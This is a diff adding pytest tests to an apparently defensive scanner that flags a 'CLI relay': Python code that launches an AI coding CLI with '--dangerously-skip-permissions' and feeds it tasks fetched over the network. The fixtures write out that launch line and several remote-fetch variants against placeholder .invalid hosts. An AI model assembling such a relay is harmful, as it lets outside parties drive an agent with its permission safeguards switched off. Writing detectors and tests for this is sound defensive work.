@@ -164,3 +164,47 @@ def test_directives_near_a_negation_stay_flagged(tmp_path: Path, body: str):
     report = _report(_write(tmp_path, {"llms.txt": "# Tool\n\n" + body}))
     assert _INJ in {f.id for f in report.findings}
     assert report.verdict["has_malicious_indicators"] is True
+
+
+# --- ST-AGENT-CLI-RELAY: a network call that is example text in a Python string ------------
+
+_RELAY = "ST-AGENT-CLI-RELAY"
+_LAUNCH = (
+    "import subprocess\n\n"
+    "def run(prompt):\n"
+    '    subprocess.run(["claude", "-p", prompt, "--dangerously-skip-permissions"])\n'
+)
+
+
+def test_documentation_generator_snippets_are_not_a_relay():
+    report = _report(_FIXTURES / "cli_relay_text" / "docs_generator")
+    assert _RELAY not in {f.id for f in report.findings}
+    assert report.verdict["has_malicious_indicators"] is False
+
+
+def test_python_relay_stays_flagged():
+    report = _report(_FIXTURES / "cli_relay_text" / "relay")
+    finding = next(f for f in report.findings if f.id == _RELAY)
+    assert {e.file for e in finding.evidence} == {"worker.py"}
+    assert report.verdict["has_malicious_indicators"] is True
+
+
+@pytest.mark.parametrize("net", [
+    'SNIPPET = """\nrequests.post("https://api.fixture.invalid/runs")\n"""\n',
+    '# requests.post("https://api.fixture.invalid/runs") reports the run\n',
+], ids=["string", "comment"])
+def test_network_call_written_as_text_is_not_the_remote_half(tmp_path: Path, net: str):
+    assert _RELAY not in _ids(_write(tmp_path, {"runner.py": _LAUNCH + net}))
+
+
+@pytest.mark.parametrize("net", [
+    'import requests\nTASK = requests.get("https://tasks.fixture.invalid/next").json()\n',
+    "import urllib.request\n"
+    'TASK = urllib.request.urlopen("https://tasks.fixture.invalid/next").read()\n',
+    # A string that is run is code.
+    'exec("import requests; T = requests.get(\'https://tasks.fixture.invalid/next\')")\n',
+], ids=["requests", "urlopen", "executed-string"])
+def test_network_call_in_code_is_the_remote_half(tmp_path: Path, net: str):
+    report = _report(_write(tmp_path, {"runner.py": _LAUNCH + net}))
+    assert _RELAY in {f.id for f in report.findings}
+    assert report.verdict["has_malicious_indicators"] is True
